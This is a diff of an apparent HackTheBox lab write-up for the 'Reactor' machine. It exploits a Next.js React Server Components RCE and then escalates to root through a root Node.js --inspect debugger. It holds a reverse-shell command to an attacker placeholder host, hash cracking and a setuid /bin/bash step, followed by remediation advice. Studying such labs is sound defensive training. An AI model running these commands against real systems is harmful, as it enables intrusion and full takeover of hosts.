@@ -12,9 +12,9 @@ tags: ["htb", "linux", "nextjs", "react2shell", "cve-2025-55182", "nodejs-inspec
 
 ## 1. Introduction
 
-**Reactor** is a modern Linux/web box showcasing two sharp, realistic vulnerabilities: an unauthenticated **React Server Components (RSC)** deserialization flaw (**CVE-2025-55182 / React2Shell**) on a Next.js monitoring dashboard, followed by a classic post-exploitation mistake—a **root-privileged Node.js process running with `--inspect` bound to `127.0.0.1:9229`**.
+**Reactor** is a modern Linux/web machine showcasing two realistic vulnerabilities: an unauthenticated **React Server Components (RSC)** deserialization flaw (**CVE-2025-55182 / React2Shell**) on a Next.js monitoring dashboard, followed by a classic post-exploitation error—a **root-privileged Node.js process running with `--inspect` bound to `127.0.0.1:9229`**.
 
-The takeaway mirrors [DevHub](/labs/devhub/): binding a debug or inspector port to `localhost` only stops external scanners. Once an attacker achieves any local shell, `127.0.0.1` is wide open.
+The takeaway mirrors [DevHub](/labs/devhub/): binding a debug or inspector socket to `localhost` only blocks external scanners. Once an attacker achieves any local shell, `127.0.0.1` is completely exposed.
 
 ---
 
@@ -25,22 +25,22 @@ External Attacker
           |
           v
   Next.js Dashboard (:3000)
-   CVE-2025-55182 (React2Shell RCE)
+   CVE-2025-55182 (React2Shell RSC Flight RCE)
           |
           v
   Initial Shell (node user)
-   Enumerate /opt/reactor-app/reactor.db
+   Enumerate /opt/reactor-app/reactor.db (SQLite)
           |
           v
   Crack Engineer MD5 Hash (Hashcat -m 0)
    SSH as engineer -> user.txt
           |
           v
-  Local Enumeration (ss -lntp)
-   Node.js --inspect on 127.0.0.1:9229 (root)
+  Local Enumeration (ss -lntp / ps aux)
+   Node.js --inspect=127.0.0.1:9229 (root)
           |
           v
-  SSH Tunnel + Chrome DevTools Protocol (CDP)
+  SSH Tunnel (-L 9229) + Chrome DevTools Protocol (CDP)
    child_process.execSync -> root.txt
 ```
 
@@ -48,7 +48,7 @@ External Attacker
 
 ## 3. Reconnaissance
 
-Start with a service and version scan:
+Start with a full TCP service and version scan:
 
 ```bash
 sudo nmap -sC -sV -p- --min-rate 1500 <TARGET_IP> -oA nmap/reactor
@@ -61,7 +61,7 @@ Open ports:
 3000/tcp  open  http  Next.js (Vary: RSC, Next-Router-State-Tree, X-Powered-By: Next.js)
 ```
 
-Notice the **`Vary: RSC, Next-Router-State-Tree`** and **`X-Powered-By: Next.js`** headers right inside the Nmap fingerprint output! That immediately confirms the application uses **React Server Components (RSC)**.
+Notice the **`Vary: RSC, Next-Router-State-Tree`** and **`X-Powered-By: Next.js`** headers right inside the Nmap fingerprint output. Those headers immediately confirm the application uses **React Server Components (RSC)** and the App Router **Flight protocol** to serialize server-to-client and action payloads.
 
 Add the hostname to `/etc/hosts`:
 
@@ -73,9 +73,11 @@ echo "<TARGET_IP> reactor.htb" | sudo tee -a /etc/hosts
 
 ## 4. Initial Access: React2Shell (`CVE-2025-55182`)
 
-Browsing `http://reactor.htb:3000` loads the *ReactorWatch* monitoring interface. Vulnerable versions of React Server Components / Next.js improperly handle deserialized **Flight protocol** payloads in Server Action requests, enabling unauthenticated Remote Code Execution (**CVE-2025-55182**).
+### Internal Mechanism
 
-Start a listener on your attacking machine:
+React Server Components execute component logic and Server Actions directly inside the Node.js runtime and communicate over the **Flight protocol** (a line-delimited serialization format sent in HTTP `POST` bodies and response streams). In vulnerable versions of React/Next.js (**CVE-2025-55182**), improper handling of deserialized Flight protocol references and chunk resolution allows an unauthenticated attacker to achieve arbitrary JavaScript execution inside the server-side Node.js process.
+
+Browsing `http://reactor.htb:3000` loads the *ReactorWatch* monitoring interface. Start a reverse-shell listener on your attacking machine:
 
 ```bash
 nc -lvnp 4444
@@ -87,10 +89,11 @@ Run a verified proof-of-concept for `CVE-2025-55182` against `http://reactor.htb
 python3 react2shell.py -u http://reactor.htb:3000 --cmd "bash -c 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'"
 ```
 
-Upgrade the shell to a full PTY:
+Upgrade the caught shell to an interactive PTY:
 
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
 ```
 
 ---
@@ -103,14 +106,14 @@ Inspect the web application directory (typically `/opt/reactor-app` or the curre
 ls -la /opt/reactor-app
 ```
 
-Inside, you will find a SQLite database (`reactor.db`). Query its tables and extract user hashes:
+Inside sits an embedded SQLite database (`reactor.db`). Because SQLite stores the entire database in a single file with no authentication layer of its own, any user with filesystem read access can inspect every table:
 
 ```bash
 sqlite3 /opt/reactor-app/reactor.db ".tables"
 sqlite3 /opt/reactor-app/reactor.db "SELECT * FROM users;"
 ```
 
-An MD5 password hash is stored for the **`engineer`** user. Crack it offline using Hashcat mode **`0`**:
+An unsalted **MD5** password hash is stored for the **`engineer`** user. Because MD5 lacks both a per-user salt and computational cost (unlike Argon2id or bcrypt), modern GPUs test billions of candidates per second. Crack it offline with Hashcat mode **`0`**:
 
 ```bash
 hashcat -m 0 engineer.hash /usr/share/wordlists/rockyou.txt -O
@@ -127,20 +130,26 @@ cat ~/user.txt
 
 ## 6. Privilege Escalation to `root` (Node.js `--inspect`)
 
-Check listening localhost ports and running process flags:
+Check listening localhost sockets and running process command-line flags:
 
 ```bash
 ss -lntp
 ps aux | grep -i node
 ```
 
-One `node` process is running as **`root`** with **`--inspect=127.0.0.1:9229`** enabled. The V8 Inspector exposes the **Chrome DevTools Protocol (CDP)** over WebSocket with **no authentication**.
+One `node` process is running as **`root`** with **`--inspect=127.0.0.1:9229`** enabled.
 
-Forward port `9229` to your attacking box over SSH:
+### Why `--inspect` Means Instant Code Execution
+
+When Node.js starts with `--inspect`, the V8 engine opens a **Chrome DevTools Protocol (CDP)** HTTP + WebSocket debugging server with **no authentication**. Anyone who can reach that TCP port can query `/json/list` to obtain the target `webSocketDebuggerUrl`, connect over WebSocket, and call `Runtime.evaluate` to execute arbitrary JavaScript—including `require('child_process').execSync(...)`—directly inside the privileged Node.js process.
+
+Forward port `9229` to your attacking machine over SSH:
 
 ```bash
 ssh -L 9229:127.0.0.1:9229 engineer@reactor.htb
 ```
+
+- `-L 9229:127.0.0.1:9229`: bind port `9229` on your local machine and tunnel connections through SSH to `127.0.0.1:9229` on the target host.
 
 Verify the debugger metadata endpoint from your machine:
 
@@ -148,14 +157,14 @@ Verify the debugger metadata endpoint from your machine:
 curl -s http://127.0.0.1:9229/json/list
 ```
 
-Connect using Chrome (`chrome://inspect`) or a lightweight CDP WebSocket client, and evaluate JavaScript inside the **root** V8 context:
+Connect using Chrome (`chrome://inspect` → Open dedicated DevTools for Node) or a lightweight CDP WebSocket client, and evaluate JavaScript inside the **root** V8 context:
 
 ```javascript
 const { execSync } = require('child_process');
 execSync('chmod +s /bin/bash');
 ```
 
-Back on your `engineer` SSH session, spawn a root shell and capture `root.txt`:
+Back on your `engineer` SSH session, spawn a root shell (`-p` preserves `euid=0`) and capture `root.txt`:
 
 ```bash
 /bin/bash -p
@@ -164,8 +173,21 @@ id && cat /root/root.txt
 
 ---
 
-## 7. Key Takeaways & Defensive Remediation
+## 7. Detection & Defensive Remediation
 
-1. **Patch Frontend Frameworks Aggressively**: React/Next.js Server Components execute code server-side—treat React/Next.js advisories with the same urgency as backend RCEs.
-2. **Never Leave `--inspect` Enabled Outside Dev**: Production Node.js services must never run with `--inspect` or `--inspect-brk`, especially as `root`.
-3. **Use Strong Password Hashing**: Never store user passwords as unsalted MD5 hashes in SQLite; use Argon2id or bcrypt.
+| Vulnerability | Defensive Control |
+|---|---|
+| React2Shell RSC deserialization (`CVE-2025-55182`) | Upgrade React and Next.js to patched versions immediately; run web runtimes as unprivileged service users with restricted filesystem access |
+| Unsalted MD5 hashes in SQLite | Replace MD5 with **Argon2id** or **bcrypt** with per-user salts and enforce strict file permissions (`0600`) on `reactor.db` |
+| Root Node.js `--inspect` listener | Never deploy production services with `--inspect` or `--inspect-brk`; run background Node.js services under dedicated non-root users; audit listening loopback sockets with `ss -lntp` |
+
+---
+
+## 8. References
+
+- **Node.js Documentation** — *Debugging Node.js & Inspector Security Implications*
+- **Chrome DevTools Protocol Specification** — `Runtime.evaluate`
+- **OWASP Password Storage Cheat Sheet** — Argon2id / bcrypt vs legacy MD5
+- **MITRE ATT&CK T1190** — *Exploit Public-Facing Application*
+- **MITRE ATT&CK T1572** — *Protocol Tunneling*
+- **MITRE ATT&CK T1548.001** — *Abuse Elevation Control Mechanism: Setuid and Setgid*
